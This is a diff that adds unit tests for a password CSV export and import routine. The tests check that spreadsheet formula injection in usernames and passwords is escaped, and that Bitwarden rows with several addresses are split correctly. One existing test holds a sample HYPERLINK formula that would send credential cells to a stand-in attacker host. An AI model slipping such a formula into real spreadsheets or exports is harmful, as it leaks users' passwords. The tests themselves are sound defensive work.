@@ -86,6 +86,22 @@ describe('printPasswordsCsv', () => {
     expect(text).toBe('name,url,username,password,note\r\nshop.example,https://shop.example,ada,plain,\r\n127.0.0.1,http://127.0.0.1:8080,"a,b","say ""hi""\nthere",\r\n')
   })
 
+  it('puts a quote before a formula that follows a separator inside a cell, and reading the file back removes it', () => {
+    const logins = [
+      { origin: 'https://a.example', username: 'x;=SUM(A1);y', password: 'p;=aa' },
+      { origin: 'https://b.example', username: "x\t+SUM(A1) a|'@f(1)", password: "k3;-9|+zz'" }
+    ]
+    const text = printPasswordsCsv(logins)
+    expect(text).toContain("x;'=SUM(A1);y")
+    expect(text).toContain("x\t'+SUM(A1) a|''@f(1)")
+    expect(parsePasswordsCsv(text)).toMatchObject({ ok: true, logins })
+  })
+
+  it('leaves a password with a separator and a sign, which calls nothing, as it is', () => {
+    const text = printPasswordsCsv([{ origin: 'https://a.example', username: 'u', password: 'a;=b|-c' }])
+    expect(text).toContain(',a;=b|-c,')
+  })
+
   it('puts a quote before a username or password a spreadsheet would run, and reading the file back removes it', () => {
     const formula = '=HYPERLINK("https://evil.example/?"&D2&D3,"x")'
     const logins = [
@@ -112,5 +128,27 @@ describe('printPasswordsCsv', () => {
       { origin: 'https://b.example:8443', username: '', password: 'é ü 漢' }
     ]
     expect(parsePasswordsCsv(printPasswordsCsv(logins))).toEqual({ ok: true, logins, skipped: 0 })
+  })
+})
+
+describe('a row with several addresses', () => {
+  const HEAD = 'login_uri,login_username,login_password\n'
+
+  it('saves a Bitwarden login once for each site its addresses name', () => {
+    const parsed = parsePasswordsCsv(`${HEAD}"https://a.example,https://login.a.example/start,https://a.example/other",ann,pw\n`)
+    expect(parsed).toEqual({ ok: true, skipped: 0, logins: [
+      { origin: 'https://a.example', username: 'ann', password: 'pw' },
+      { origin: 'https://login.a.example', username: 'ann', password: 'pw' }
+    ] })
+  })
+
+  it('takes a line break as a comma, and passes over a part that is no web address', () => {
+    const parsed = parsePasswordsCsv(`${HEAD}"androidapp://x.y\nhttps://b.example/?ids=1,2",bo,pw\n`)
+    expect(parsed).toEqual({ ok: true, skipped: 0, logins: [{ origin: 'https://b.example', username: 'bo', password: 'pw' }] })
+  })
+
+  it('never files a login under a host made of two addresses', () => {
+    const parsed = parsePasswordsCsv('url,username,password\n"https://a.example,https://b.example",u,pw\n')
+    expect(parsed).toEqual({ ok: true, skipped: 1, logins: [] })
   })
 })
